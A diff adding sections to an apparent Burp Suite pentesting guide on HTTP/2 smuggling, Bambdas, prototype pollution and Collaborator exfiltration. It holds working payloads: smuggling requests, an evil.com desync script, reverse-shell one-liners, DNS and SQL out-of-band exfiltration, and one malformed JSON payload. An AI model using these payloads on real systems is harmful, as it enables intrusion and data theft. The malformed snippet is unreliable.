@@ -2200,6 +2200,1082 @@ Sequencer:
 - I scanned without tuning insertion points and waited hours for results full of noise. Now I tune first, scan second.
 - I believed the protocol column in the proxy history. Burp labels traffic by port, so anything on port 443 shows as TLS even when it is not. I check the handshake before I believe the label.
 
+## 29. HTTP/2 request smuggling: H2.CL, H2.TE, response queue poisoning
+
+HTTP/2 is a binary framing protocol — every message length is baked into frame headers, so in theory there is no length ambiguity. In practice, CDNs and load balancers downgrade HTTP/2 requests to HTTP/1.1 before forwarding them to the back-end, and that translation re-introduces the length-header problem. This is the dominant smuggling vector in 2026: in a single two-week 2025 research sprint, James Kettle's PortSwigger team earned over $350,000 in bounties exploiting HTTP/2 downgrade smuggling across Akamai (CVE-2025-32094), Cloudflare, and Netlify. Use it on any target behind a CDN/load balancer that speaks HTTP/2 to clients.
+
+```
+H2.CL — smuggling via a Content-Length the front-end ignores:
+  In pure HTTP/2, content-length is meaningless — the frame length IS the
+  message length. But many front-ends pass content-length through to the
+  back-end unchanged during downgrade. If the front-end ignores your
+  content-length (trusting the H2 frame length) but the back-end honours
+  it, you have H2.CL. The Netflix vulnerability that paid $20,000 worked
+  exactly like this (Zuul proxy forwarded Content-Length to a Netty
+  back-end; Netty trusted it).
+
+  HTTP/2 request (sent to CDN):
+  :method POST
+  :path /
+  :authority target.com
+  content-length: 0
+
+  GET /admin HTTP/1.1
+  Host: target.com
+  X: x
+
+  What happens: the CDN sees an HTTP/2 frame with length 50 bytes (the
+  full request including the smuggled prefix). It downgrades and sends the
+  back-end a request with Content-Length: 0. The back-end thinks the POST
+  body is empty, so the trailing bytes (GET /admin...) are left sitting on
+  the shared TCP connection, poisoning the next victim's request queue.
+
+  In Burp Repeater (make sure "Update Content-Length" is OFF):
+  POST / HTTP/2
+  Host: target.com
+  Content-Length: 0
+  GET /admin HTTP/1.1
+  Host: target.com
+  X: ignore-me
+
+  PortSwigger Academy's canonical H2.CL example:
+  Front-end (HTTP/2):
+  :method        POST
+  :path          /example
+  :authority     vulnerable-website.com
+  content-type   application/x-www-form-urlencoded
+  content-length 0
+  GET /admin HTTP/1.1
+  Host: vulnerable-website.com
+  Content-Length: 10
+  x=1
+
+  Back-end (HTTP/1) sees:
+  POST /example HTTP/1.1, Host: vulnerable-website.com,
+  Content-Type: application/x-www-form-urlencoded, Content-Length: 0,
+  GET /admin HTTP/1.1, Host: vulnerable-website.com,
+  Content-Length: 10, x=1
+  GET / H
+
+  Academy tip: when you want headers from the victim's request appended
+  to your smuggled prefix, they can interfere (duplicate header errors).
+  Mitigate by including a trailing parameter and a Content-Length header
+  in the smuggled prefix that is slightly longer than the body — the
+  victim's request is still appended but truncated before the headers.
+```
+
+```
+H2.TE — Transfer-Encoding smuggling + CRLF injection browsers cannot send:
+  HTTP/1.1 uses \r\n to separate headers, so you cannot inject newlines
+  into HTTP/1.1 header values. But HTTP/2 is binary — headers are
+  length-prefixed, not newline-delimited, so a transfer-encoding header
+  value containing \r\nchunked is perfectly valid to HTTP/2. The RFC says
+  any server receiving such a header must reject it. Many do not.
+
+  HTTP/2 request:
+  :method POST
+  :path /
+  foo: bar\r\ntransfer-encoding: chunked
+
+  [chunked body with smuggled prefix]
+
+  The CDN forwards foo: bar and what it thinks is a harmless continuation.
+  The back-end parses it as two headers: foo: bar and
+  transfer-encoding: chunked. Now the back-end thinks this is a chunked
+  request, and everything after the terminating 0\r\n\r\n chunk is treated
+  as the start of the next request. Netlify had this exact vulnerability,
+  affecting Firefox's start page at start.mozilla.org and every other site
+  on their platform — the root cause was Netlify's CDN not validating
+  header field values for illegal characters before downgrading.
+
+  Academy's H2.TE example:
+  Front-end (HTTP/2):
+  :method           POST
+  :path             /example
+  :authority        vulnerable-website.com
+  content-type      application/x-www-form-urlencoded
+  transfer-encoding chunked
+  0
+  GET /admin HTTP/1.1
+  Host: vulnerable-website.com
+  Foo: bar
+
+  Back-end (HTTP/1) sees:
+  POST /example HTTP/1.1, Host: vulnerable-website.com,
+  Content-Type: application/x-www-form-urlencoded,
+  Transfer-Encoding: chunked, 0,
+  GET /admin HTTP/1.1, Host: vulnerable-website.com, Foo: bar
+
+  How to inject CRLF in Burp: use the Inspector panel (not Repeater's
+  text view). Right-click on the header → Inspector → manually paste the
+  raw bytes including \r\n. Or: Inspector → Headers → click + to add a
+  custom header, Name: Foo, Value: bar + Shift+Enter (inserts \r\n) +
+  smuggled content. Look for Burp's warning "Contains headers that cannot
+  be fully represented using HTTP/1". Detection probe: in a Burp HTTP/2
+  request, use Inspector to add header foo: bar\r\ntransfer-encoding:
+  chunked, then watch for timeout or behavioural difference on the
+  back-end. A timeout on the chunked body read confirms TE was injected.
+```
+
+```
+HTTP/2 request splitting (smuggle in the headers, not the body):
+  When HTTP/2 downgrading is in play, you can cause the split to occur in
+  the headers instead of the body. This is more versatile because you are
+  not dependent on request methods that are allowed to contain a body —
+  you can even use a GET request:
+  :method     GET
+  :path       /
+  :authority  vulnerable-website.com
+  foo         bar\r\n \r\n GET /admin HTTP/1.1\r\n Host: vulnerable-website.com
+  This is also useful when content-length is validated and the back-end
+  does not support chunked encoding.
+
+  Accounting for front-end rewriting: to split a request in the headers
+  you must understand how the front-end rewrites the request. Front-end
+  servers typically strip the :authority pseudo-header and replace it with
+  a new HTTP/1 Host header during downgrading. Some append the new Host
+  header to the end of the header list — which is AFTER the point where
+  the request will split on the back-end, so the first request would have
+  no Host header and the smuggled request would have two. Fix: position
+  your injected Host header so it ends up in the first request once the
+  split occurs:
+  :method     GET
+  :path       /
+  :authority  vulnerable-website.com
+  foo         bar\r\n Host: vulnerable-website.com\r\n \r\n GET /admin HTTP/1.1
+  Adjust the positioning of any internal headers you want to inject the
+  same way. Academy tip: this split triggers response queue poisoning, but
+  you can also smuggle prefixes for classic request smuggling this way —
+  include a trailing body parameter in the smuggled prefix with a
+  Content-Length slightly longer than the body so the victim's request is
+  truncated before the headers.
+
+Hidden HTTP/2 support — force Burp Repeater to use HTTP/2:
+  Browsers and Burp only use HTTP/2 with servers that explicitly advertise
+  support via ALPN in the TLS handshake. Some servers support HTTP/2 but
+  fail to declare it due to misconfiguration, so testers overlook viable
+  HTTP/2 attack surface. To force Burp Repeater to use HTTP/2 manually:
+  1. Settings dialog → Tools > Repeater.
+  2. Under Connections, enable "Allow HTTP/2 ALPN override".
+  3. In Repeater, go to the Inspector panel → Request attributes.
+  4. Use the switch to set Protocol to HTTP/2. Burp now sends all
+     requests on this tab using HTTP/2, regardless of whether the
+     server advertises support.
+  Note: Burp Scanner automatically detects instances of hidden HTTP/2
+  support in Professional.
+```
+
+```
+Response queue poisoning — the catastrophic follow-on:
+  A powerful form of request smuggling that causes a front-end server to
+  start mapping responses from the back-end to the wrong requests: all
+  users of the same front-end/back-end connection are persistently served
+  responses intended for someone else. Achieved by smuggling a COMPLETE
+  request, eliciting two responses from the back-end when the front-end
+  only expects one. Impact is normally catastrophic — the attacker captures
+  other users' responses (sensitive data, session tokens, full account
+  access), and it breaks the site for other users on the same connection.
+
+  Criteria:
+  - The TCP connection between front-end and back-end is reused for
+    multiple request/response cycles.
+  - The attacker can smuggle a complete, standalone request that receives
+    its own distinct response from the back-end.
+  - The attack does not result in either server closing the TCP connection
+    (servers generally close connections on invalid requests).
+
+  Smuggle a complete request (exactly two requests in one) — no invalid
+  requests hit the back-end, so the connection stays open:
+  Front-end (CL) sends:
+  POST / HTTP/1.1
+  Host: vulnerable-website.com
+  Content-Type: x-www-form-urlencoded
+  Content-Length: 61
+  Transfer-Encoding: chunked
+
+  0
+
+  GET /anything HTTP/1.1
+  Host: vulnerable-website.com
+
+  GET / HTTP/1.1
+  Host: vulnerable-website.com
+
+  Back-end (TE) sees the same two requests and sends two responses.
+  The front-end maps the first response to the initial "wrapper" request;
+  the unexpected second response is held in a queue. When the front-end
+  receives another request, it forwards it to the back-end, but issues the
+  first response in the queue — the leftover response to the smuggled
+  request. The correct response is left without a matching request, and
+  the cycle repeats. Once the queue is poisoned, the attacker just sends
+  an arbitrary request to capture another user's response — automate with
+  Burp Intruder to reissue the request and grab an assortment of responses
+  intended for different users. A connection commonly terminates after
+  ~100 requests; repoisoning a new connection is trivial. Academy tip:
+  use a non-existent path in both requests you send, so your own requests
+  consistently receive a 404 and stolen responses stand out. This attack
+  works via both classic HTTP/1 smuggling and HTTP/2 downgrading.
+
+HTTP request tunnelling — smuggling without connection reuse:
+  Many smuggling attacks only work because the same front-end/back-end
+  connection handles multiple requests. HTTP request tunnelling crafts
+  high-severity exploits even when there is NO connection reuse at all —
+  a widespread but overlooked smuggling variant typically mistaken for a
+  false positive (Kettle's 2021 paper). The Academy covers it as a full
+  section with labs; the core idea is that the desync is used to tunnel a
+  request through to the back-end on the attacker's own connection rather
+  than poisoning a shared one.
+
+0.CL and H2.0 — no obfuscation needed:
+  CL.0 occurs when a back-end silently ignores the Content-Length header
+  for certain request types (usually static resource paths, server-level
+  redirects, or endpoints that do not expect a body). The front-end still
+  uses Content-Length to determine where the request ends. The back-end
+  ignores it and treats everything after the headers as the start of the
+  next request. Amazon.com had this: requests to /b/ ignored
+  Content-Length, and Kettle confirmed it by storing live users' complete
+  requests, including auth tokens, in his own shopping list:
+  POST /b/ HTTP/1.1
+  Host: www.amazon.com
+  Content-Length: 31
+  GET /account HTTP/1.1
+  X: x
+  H2.0 is the same thing via HTTP/2 downgrade — AWS ALB was vulnerable to
+  a variant where omitting Content-Length entirely (valid in HTTP/2 since
+  the frame has its own length) confused the back-end, which always
+  expected a Content-Length after downgrading. The Academy adds: 0.CL was
+  long considered unexploitable due to connection deadlocks, but combining
+  a 0.CL attack with an early-response gadget (making the back-end respond
+  before receiving the complete request body) breaks the deadlock, then a
+  double desync builds a full exploit (Kettle's 2025 paper
+  "HTTP/1.1 Must Die").
+
+Browser-driven desync (client-side desync, CSD):
+  CL.0 desyncs can sometimes be triggered with a completely valid HTTP/1.1
+  request — which means a BROWSER can deliver the attack. The victim's
+  browser poisons its own connection to the target. This works on
+  single-server websites with no front-end/back-end architecture, an attack
+  surface previously unreachable:
+```javascript
+// Attacker-hosted JavaScript (evil.com/exploit.js)
+// Victim's browser runs this when they visit evil.com
+fetch('https://target.com/static/resource', {
+    method: 'POST',
+    body: 'GET /account HTTP/1.1\r\nHost: target.com\r\nX-Ignore: x',
+    mode: 'no-cors',
+    credentials: 'include'
+}).then(() => {
+    // Second request, gets prepended with our smuggled prefix
+    fetch('https://target.com/', {
+        mode: 'no-cors',
+        credentials: 'include'
+    });
+});
+```
+
+How to find these in the wild (workflow + detection):
+  1. Install the Burp extension HTTP Request Smuggler (PortSwigger).
+     Burp → Extender → BApp Store → HTTP Request Smuggler → Install
+  2. Right-click the target in the site map → Scan for request smuggling.
+  3. For manual H2.CL testing, CRITICAL setup:
+     - In Repeater: uncheck "Update Content-Length"
+     - Enable "Allow HTTP/2 ALPN override" if target is HTTP/2
+     - In Headers tab: add content-length header manually with mismatched value
+  4. Probe for CL.0 manually on likely endpoints:
+     - Static files (/robots.txt, /favicon.ico, /sitemap.xml)
+     - Server-level redirects (HTTP → HTTPS)
+     - Error pages (trigger a 404 or 500)
+
+  CL.0 probe:
+  POST /robots.txt HTTP/1.1
+  Host: target.com
+  Content-Length: 41
+  GET /hopefully404 HTTP/1.1
+  X: x
+  If you get an immediate response and the second request returns 404
+  (confirming it was processed), you have CL.0. If a probe hangs for 10+
+  seconds (server timeout), that is almost always a positive signal; an
+  immediate response means the server correctly parsed the length and
+  rejected the probe.
+
+  CDN fingerprinting before testing:
+```bash
+curl -sI https://target.com | grep -E 'server:|via:|x-powered-by:|cf-ray:|x-amz|x-cache'
+# cf-ray → Cloudflare (upstream HTTP/1)
+# x-amz-cf-id → AWS CloudFront (upstream HTTP/1, known H2.0 issues)
+# x-cache → likely Varnish/Fastly
+```
+  Tooling: HTTP Request Smuggler (detect CL.TE/TE.CL/CL.0/0.CL/CSD, build
+  attacks), Turbo Intruder (single-packet / precise byte control), Burp
+  Repeater ("Send group in sequence over single connection") for manual
+  cross-request confirmation, smuggler.py
+  (python3 smuggler.py -u https://TARGET/), h2csmuggler.py for h2c upgrade
+  smuggling (python3 h2csmuggler.py -x https://TARGET/ http://TARGET/admin).
+  The robust fix is end-to-end HTTP/2 with no downgrade — confirmed working
+  on HAProxy, F5 Big-IP, and Google Cloud; nginx, Akamai, CloudFront, and
+  Fastly do not yet support upstream HTTP/2, which is why this class is
+  not going away.
+```
+
+## 30. Bambda: custom Java scripting for filters, columns, and scan checks
+
+Bambdas are Java lambda expressions that run inline in Burp Suite. They replace most custom extensions for HTTP-history triage: instead of clicking through checkbox filters, you write a small Java snippet that Burp compiles on the fly. Five types exist: table filters (control which rows appear in proxy history, logger, or site map), custom columns (add new columns to those tables to surface data you care about), match and replace rules (modify requests/responses passing through the proxy), custom actions (extract, transform, or act on data in Repeater), and custom scan checks (active and passive scan checks written in Java). Table filters work in both editions; all other types require Professional. They use the Montoya API — the key objects are `ProxyHttpRequestResponse` and `Utilities` (site-map scripts also get `SiteMapNode`). PortSwigger maintains a script library at github.com/PortSwigger/bambdas, and the BApp Store has an AI Bambda Generator that drafts a Bambda from a plain-English description using Burp AI (needs Burp AI credits). Since release 2025.9, custom scan checks can also be written in Java through the Montoya API.
+
+```
+Loading a Bambda:
+  To load a filter:
+    1. Go to Proxy > HTTP history.
+    2. Click the filter bar at the top to open the HTTP history filter window.
+    3. Go to the Script mode tab.
+    4. Paste your code and click Apply & close.
+
+  To add a custom column:
+    1. Go to Proxy > HTTP history.
+    2. Click the options menu (vertical icon above the table) → Add custom column.
+    3. Paste your code and click Apply.
+
+  To debug: use the Bambda output console — anything logged with
+  logging.logToOutput(...) appears there.
+
+  Site map scripts:
+    1. Target > Site map → click the filter bar → Site map filter window.
+    2. Click Script mode → Load (from your Bambda library) or New > From template.
+    3. Write your script in Java → Apply to compile and test.
+    Burp compiles the script and applies it to every item already logged
+    in the site map, and to any future items. You can convert filter
+    settings to a script as a starting point (click "Convert to script"
+    at the bottom of the Site map filter window).
+    Keyboard shortcuts: Save Ctrl+S / Cmd+S, Save as Ctrl+Shift+S,
+    Create new script Ctrl+N.
+
+Example 1 — simple HTTP filter Bambda (3XX + session cookie):
+```java
+//////////////////////////////
+// SECTION: Entrance checks //
+//////////////////////////////
+// No response received, not logging it
+if (!requestResponse.hasResponse()) {
+    return false;
+}
+
+/////////////////////////////////////
+// SECTION: Final filtering checks //
+/////////////////////////////////////
+
+// store the response object in a variable for easier usage
+var response = requestResponse.response();
+
+return response.isStatusCodeClass(StatusCodeClass.CLASS_3XX_REDIRECTION) &&
+       response.hasCookie("session");
+```
+  It checks a response exists, verifies a 3XX status code, and checks the
+  session cookie is set. A Bambda filter returns a boolean: true shows the
+  row, false hides it. Standard Java libraries work inside the filter —
+  java.util.regex, java.util.Base64, even logic to parse JSON/XML bodies in
+  real time. Bambda filters maintain high throughput even on multi-gigabyte
+  state files, where complex regex UI filters make the UI hang.
+
+Example 2 — capture POST requests and save them for SQLMap:
+```java
+//////////////////////////////
+// SECTION: Entrance checks //
+//////////////////////////////
+// Check if the request is POST
+if (!requestResponse.request().method().equalsIgnoreCase("POST")) {
+    return false;
+}
+
+// Check if the request body is not empty
+if (requestResponse.request().body().length() == 0) {
+    return false;
+}
+
+// NOTE: Uncomment only if scope is defined or nothing will be shown
+// if (!requestResponse.request().isInScope()) {
+//     return false;
+// }
+
+//////////////////////////////////
+// SECTION: Request persistance //
+//////////////////////////////////
+// Get the raw request data to allow running sqlmap like
+// `sqlmap -r <request file>`
+var request_data = requestResponse.request().toString();
+
+//////////////////////////////
+// SECTION: Create filename //
+//////////////////////////////
+// Get the path and normalize it dropping any "/"
+var normalized_path = requestResponse.request().pathWithoutQuery()
+                      .replace("/", "_");
+
+// Get the eventually present query parameters and extract their names only
+var normalized_query_params = "";
+
+var separated_query_params = requestResponse.request().query().split("&");
+
+for(var param : separated_query_params) {
+ normalized_query_params += param.split("=")[0].toLowerCase() + "-";
+}
+
+// Drop the eventually present last "-" in the query parameters
+if(normalized_query_params.endsWith("-")) {
+    normalized_query_params = normalized_query_params.substring(
+      0,
+      normalized_query_params.length() - 1
+    );
+}
+
+// This will result in a format like:
+//   Real URL:         example.com/api/test?parameter1=1&parameter2=0
+//   Normalized path:  example.com_api_test.parameter1-parameter2.req
+var filename = requestResponse.request().headerValue("Host") + "_" +
+  normalized_path +
+  (
+    normalized_query_params.length() != 0
+    ? "." + normalized_query_params
+    : ""
+  ) + ".req";
+
+// Save the request data to a file
+// NOTE: The file is by default stored into the Burp working directory
+OutputStream out = new FileOutputStream(new File(filename));
+
+out.write(request_data.getBytes());
+
+out.close();
+
+// Return true to log this request
+return true;
+```
+  Then run sqlmap -r <request file> against the saved file.
+
+Example 3 — PII filter Bambda:
+```java
+// Bambda Filter: Detects potential Indian PII (PAN Card & Aadhaar patterns)
+// To be used in Burp Proxy or Logger Bambda filter tab
+String body = requestResponse.response().bodyToString();
+boolean hasPAN = body.matches(".*[A-Z]{5}[0-9]{4}[A-Z]{1}.*");
+boolean hasAadhaar = body.matches(".*[0-9]{4} [0-9]{4} [0-9]{4}.*");
+return hasPAN || hasAadhaar;
+```
+
+PortSwigger's own workshop exercises (what to practise):
+  Exercise A: Proxy History Intelligence — build a custom column that
+  extracts the X-Cache header, so you can see at a glance which responses
+  came from the cache versus the origin, plus a companion filter that keeps
+  only cache hits.
+  Exercise B: JWT Triage — build a filter that keeps only requests carrying
+  a JWT, and a custom column that Base64url-decodes the token's header
+  segment and surfaces its alg claim, so weak algorithm configurations
+  stand out without opening a single request.
+  Exercise C: Custom Scan Checks (Professional only) — write two scan-check
+  Bambdas that report issues Burp's built-in scanner does not: a passive
+  check that raises an issue when a response leaks information, and an
+  active check that injects a payload and confirms a finding from the
+  response, each with a meaningful name, severity, confidence, and detail.
+```
+
+## 31. DOM XSS and prototype pollution with DOM Invader
+
+DOM Invader is a browser tool installed in Burp Suite's built-in Chromium browser. It detects DOM XSS and other client-side vulnerabilities (prototype pollution, DOM clobbering) by automatically instrumenting JavaScript sources and sinks. It ships with Burp and only needs to be enabled. It adds a tab to the browser's DevTools panel that lets you: identify controllable sinks in real time (including context — attribute, HTML, URL, JS — and applied sanitization); log, edit and resend postMessage() web-messages, or let the extension mutate them automatically; detect client-side prototype-pollution sources and scan for gadget-to-sink chains, generating PoCs on the fly; find DOM clobbering vectors (e.g. id/name collisions that overwrite global variables); fine-tune behaviour via a rich Settings UI (custom canary, auto-injection, redirect blocking, source/sink lists).
+
+```
+Enabling it and the canary:
+  1. Open Proxy → Intercept → Open Browser (Burp's embedded browser).
+  2. Click the Burp Suite logo (top-right). If hidden, click the jigsaw-piece first.
+  3. In the DOM Invader tab, toggle Enable DOM Invader ON and press Reload.
+  4. Open DevTools (F12 / Right-click → Inspect) and dock it.
+     A new DOM Invader panel appears.
+
+  A canary is a random marker string (e.g. xh9XKYlV) that DOM Invader
+  tracks. You can copy it and manually inject it in parameters, forms,
+  WebSocket frames, web-messages, etc.; use Inject URL params / Inject
+  forms buttons to open a new tab where the canary is appended to every
+  query key/value or form field automatically; search for an empty canary
+  to reveal all sinks regardless of exploitability (great for
+  reconnaissance). Burp 2024.12 introduced Canary settings (Burp-logo →
+  DOM Invader → Canary): randomize or set a custom string (helpful for
+  multi-tab testing or when the default value appears naturally on the
+  page), copy the value; changes require Reload. Use a distinct canary —
+  avoid common strings like test, otherwise false positives occur. Disable
+  heavy sinks (eval, innerHTML) temporarily if they break page
+  functionality. Combine with Burp Repeater & Proxy — replicate the browser
+  request/response that produced a vulnerable state and craft final exploit
+  URLs. Remember frame scope — sources/sinks are displayed per browsing
+  context; vulnerabilities inside iframes might need manual focus. Export
+  evidence: right-click the DOM Invader panel → Save screenshot.
+
+postMessage testing:
+  The Messages sub-tab records every window.postMessage() call, showing
+  origin, source, and data usage. Modify & resend: double-click a message,
+  edit data, and press Send (Burp Repeater-like). Auto-fuzz: enable
+  Postmessage interception → Auto-mutate in settings to let DOM Invader
+  generate canary-based payloads and replay them to the handler. Field
+  meanings: origin — whether the handler validates event.origin; data —
+  payload location (if unused, the sink is irrelevant); source —
+  iframe/window reference validation, often weaker than strict-origin
+  checking.
+
+Prototype pollution — the full workflow:
+  Prototype pollution: every JavaScript object shares a hidden parent, and
+  if an attacker can reach that parent through a name like __proto__, one
+  write changes what EVERY object appears to contain — including objects
+  the code has not created yet. A recursive merge walks for (const key in
+  source) and copies each key into a target; if __proto__ is copied, the
+  prototype is polluted.
+
+  Enable under Settings → Attack types → Prototype pollution (disabled by
+  default to avoid interfering with the target site's functionality; click
+  Reload after enabling). Workflow:
+  1. Browse – DOM Invader flags pollution sources (__proto__, constructor,
+     prototype) found in URL/query/hash or JSON web-messages.
+  2. Test – click Test to open a PoC tab where Object.prototype.testproperty
+     should exist:
+     let obj = {};
+     console.log(obj.testproperty); // → 'DOM_INVADER_PP_POC'
+     In the console, create a new object (let myObject = {};) and confirm
+     it inherited testproperty via the prototype chain.
+  3. Scan for gadgets – DOM Invader bruteforces property names and tracks
+     whether any end up in dangerous sinks (e.g. innerHTML).
+  4. Exploit – when a gadget-sink chain is found an Exploit button appears
+     that chains source + gadget + sink to trigger alert.
+  Advanced settings (cog icon): Remove CSP / X-Frame-Options to keep
+  iframes workable during gadget scanning; scan techniques in separate
+  frames to avoid __proto__ vs constructor interference; disable techniques
+  individually for fragile apps.
+
+Pollution vectors and gadget payloads (manual, when DOM Invader is not enough):
+  Key syntaxes — try ALL of them, and both client-side (DOM Invader
+  gadget scan) and server-side (status/JSON reflection):
+    __proto__[x]=1
+    __proto__.x=1
+    constructor[prototype][x]=1
+    constructor.prototype.x=1
+
+  Common gadgets for DOM XSS:
+    innerHTML gadget:   ?__proto__[innerHTML]=<img/src/onerror=alert(1)>
+    jQuery $.html():     ?__proto__[html]=<img/src/onerror=alert(1)>
+    transport URL gadget (analytics scripts):
+                         ?__proto__[transport_url]=data:,alert(1)//
+    Sanitizer bypass via prototype pollution:
+                         ?__proto__[allowedTags]=<script>
+                         ?__proto__[tagName]=IMG
+
+  Confirm a hit: the positive signal is a polluted property surviving on
+  the prototype, then a gadget firing. Client-side: after the payload,
+  ({}).polluted (or Object.prototype.polluted) returns your value in the
+  console. Two-stage proof: (1) show pollution lands, (2) show a gadget
+  consumes it (DOM-XSS sink, RCE via template/child_process, or auth flag
+  like isAdmin).
+
+Privilege escalation via prototype pollution (server-side, Cobalt lab):
+  The lab's securityLog function used node.extend to concatenate two JSON
+  objects — node.extend is vulnerable to prototype pollution, which pollutes
+  the credentials DB and bypasses the checkAdmin function. Payload, sent as
+  an unauthenticated user to the admin/check_url route:
+```json
+{, "__proto__":{, "isAdmin":true, }, }
+```
+  Steps: send the POST request to admin/check_url in Burp with this payload,
+  Content-Type: application/json, and remove the value of the admin_session
+  cookie. Before pollution the guest credentials are
+  {"username":"guest", "password":"pass123", "cookie": "..."}; after
+  pollution they become {"username":"guest", "password":"pass123",
+  "cookie": "...", "isAdmin":true} — then navigate to the URL downloader
+  section and the checkAdmin check is bypassed. After gaining admin access
+  the lab chained to command injection (the route passed the URL to exec
+  without argument escaping) and a reverse shell:
+  ;`rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 127.0.0.1 4444 >/tmp/f` #
+  (The semicolon breaks/separates the wget command.)
+
+RCE in Kibana via prototype pollution (CVE-2019-7609):
+  Kibana versions <5.3.13, >=6.4.0 <6.4.3 — arbitrary code execution in the
+  Timelion visualizer. Paste in Timelion:
+  .es(*).props(label.__proto__.env.AAAA='require("child_process").exec("bash -c \'bash -i>& /dev/tcp/127.0.0.1/6666 0>&1\'");//')
+  .props(label.__proto__.env.NODE_OPTIONS='--require /proc/self/environ')
+  This sets two environment variables via prototype pollution and uses a
+  bash reverse shell. Start the Netcat listener, run the payload in Timelion,
+  then navigate to Canvas to spawn a new process and get the reverse shell.
+
+DOM XSS via prototype pollution using DOM Invader (Cobalt lab steps):
+  1. Find a source to add arbitrary properties to the global Object.prototype.
+  2. Identify a gadget property that allows execution of arbitrary JavaScript.
+  3. Combine these to call alert().
+  4. Open Burp Suite → Proxy > Intercept → Open browser.
+  5. Click the top-right extension → open DOM Invader → turn on:
+     - DOM Invader
+     - Prototype pollution
+  6. Reload the browser after updating the settings.
+  7. Open the vulnerable lab application → Inspect elements → DOM Invader tab.
+  8. Observe the prototype pollution alert and start the scan for gadgets.
+  9. The scan opens a new window with the result — the application is
+     vulnerable. In that window, open Inspect → DOM Invader tab.
+  10. Click on Exploit to perform the XSS attack.
+
+DOM clobbering (also in DOM Invader):
+  Toggle Attack types → DOM clobbering. DOM Invader monitors dynamically
+  created elements whose id/name attributes collide with global variables
+  or form objects (<input name="location"> → clobbers window.location).
+  An entry is produced whenever user-controlled markup leads to variable
+  replacement. The same root cause as prototype pollution and mutation XSS
+  (mXSS): two components disagree about what a string of bytes means.
+  A sanitiser parses input, decides it is safe, and hands back a string —
+  but when the browser re-parses that string into the page it becomes
+  executable markup. DOM Invader is split into Main / Attack Types / Misc /
+  Canary categories; Misc includes redirect prevention (block client-side
+  redirects so the sink list is not lost), breakpoint before redirect
+  (pause JS just before redirect for call-stack inspection), and inject
+  canary into all sources.
+
+Mutation XSS (mXSS) — beats a sanitiser:
+  A sanitiser parses the input, decides it is safe, and hands back a
+  string — but when the browser re-parses that string into the page, it
+  becomes executable markup. The cleaner passes a string as safe; the
+  browser's re-serialisation differs from the sanitiser's check. Test by
+  submitting markup that survives sanitisation but mutates on re-parse
+  (classic vectors involve <noscript>, <style>, <math>/<svg> namespace
+  confusion, and <form><math><mtext> chains). This is a distinct class
+  from reflected/stored/DOM XSS.
+```
+
+## 32. Advanced Collaborator exfiltration: DNS, OOB SQLi, SMTP
+
+Blind injection gives you execution but no visible output. The fix is to make the server look up a domain whose subdomain is built from the command's output, so the data rides inside the DNS query that reaches Burp Collaborator. DNS resolution is almost always permitted even on locked-down hosts, so it is a reliable channel when nothing else gets out — and it works from deep inside, past firewalls that only allow DNS.
+
+```
+DNS exfiltration of command output (PortSwigger lab, exact walkthrough):
+  The injection point is the feedback email parameter; the response is
+  still blind ({}).
+  Send POST /feedback/submit to Repeater, set the email parameter to:
+  email=test@test.com||nslookup `whoami`.BURP-COLLABORATOR-SUBDOMAIN||
+
+  The backticks are command substitution: the shell runs whoami first
+  and drops its output in place, so the name actually looked up becomes
+  <the-username>.BURP-COLLABORATOR-SUBDOMAIN. (Backticks are the older
+  form; $(whoami) does the same thing.) The || pair wraps it exactly as
+  in the time-delay lab — the leading || runs our command when the
+  application's original command fails, and the trailing || keeps the
+  rest of the line a harmless branch — and nslookup performs the DNS
+  lookup that carries the username to Collaborator.
+
+  Select the placeholder, right-click, choose "Insert Collaborator payload"
+  so Burp fills in a unique Collaborator subdomain, then send it.
+  Open the Collaborator tab → Poll now. The server's lookup arrives as a
+  DNS interaction; select it and look at Description → DNS query → Raw.
+  The first label of the queried domain is the output of whoami.
+
+  The DNS label limits (critical): each DNS label (one dot-separated piece
+  of the name) is at most 63 characters and 253 for the whole name, and a
+  label may contain only letters, digits, and hyphens. Short, simple output
+  like a username fits cleanly. Output with spaces, slashes, or newlines
+  is not a valid label, and anything past those length limits either makes
+  the lookup fail or gets cut off — so real exfiltration base64- or
+  hex-encodes the data and splits it across several lookups before putting
+  it in the subdomain. Exfiltrate secrets over DNS the same way — file
+  contents, environment variables, or credentials, one chunk at a time,
+  encoded into subdomains.
+
+OOB SQL injection exfiltration by database:
+  The general pattern: craft a query that concatenates the data you want
+  into a hostname, then use a function that performs a network lookup:
+  FUNCTION('subdomain.' || (SELECT-DATA-QUERY) || '.attacker-domain.com').
+
+  MSSQL — xp_dirtree (the king of OOB): Microsoft SQL Server is the king
+  of this technique because it has native functions to interact with the
+  file system and UNC paths.
+  -- OOB validation (does the server call out at all?):
+  '; DECLARE @h varchar(8000); SELECT @h = 'master'+'.burp123.burpcollaborator.net'; EXEC master..xp_dirtree @h; --
+  -- Result in Collaborator: a DNS interaction for master.burp123...
+
+  -- Data exfiltration (put the data in the subdomain):
+  '; DECLARE @data varchar(1024); SELECT @data = (SELECT user_name()); DECLARE @target varchar(1024); SELECT @target = '\\'+@data+'.burp123.burpcollaborator.net\foo'; EXEC master..xp_dirtree @target; --
+  -- Result in Collaborator: a DNS query for dbo.burp123.burpcollaborator.net
+  -- Stolen data: dbo (the database owner)
+
+  -- Short form:
+  DECLARE @p varchar(1024); SELECT @p=(SELECT SYSTEM_USER); EXEC('master..xp_dirtree "\\'+@p+'.your-collab.net\a"');
+  -- MSSQL DNS exfil variant:
+  ...; EXEC master..xp_dirtree '\\COLLAB\x'
+
+  MySQL — LOAD_FILE with UNC (Windows only): requirements — the MySQL
+  server must run on Windows, and secure_file_priv must be empty (disabled).
+  -- Validation + exfil:
+  ' UNION SELECT 1, LOAD_FILE(CONCAT('\\\\', (SELECT version()), '.burp123.burpcollaborator.net\\a.txt')), 3, 4 -- -
+  -- Short form:
+  SELECT LOAD_FILE(CONCAT('\\\\',(SELECT user()),'.your-collab.net\\a'));
+  -- Blind SQLi DNS exfil (MySQL):
+  ... AND (SELECT LOAD_FILE('\\\\COLLAB\\x'))
+
+  Oracle:
+  SELECT DBMS_LDAP.INIT((SELECT user FROM dual) || '.your-collab.net') FROM dual
+  -- Also: UTL_HTTP.REQUEST, UTL_INADDR.GET_HOST_ADDRESS
+  -- Blind XXE-style OOB (Oracle EXTRACTVALUE):
+  EXTRACTVALUE(xmltype('<?xml ...<!DOCTYPE root [<!ENTITY % x SYSTEM "http://COLLAB">'), '/l')
+
+  PostgreSQL: COPY ... FROM PROGRAM / COPY ... TO PROGRAM variants and
+  dblink are the documented OOB routes.
+
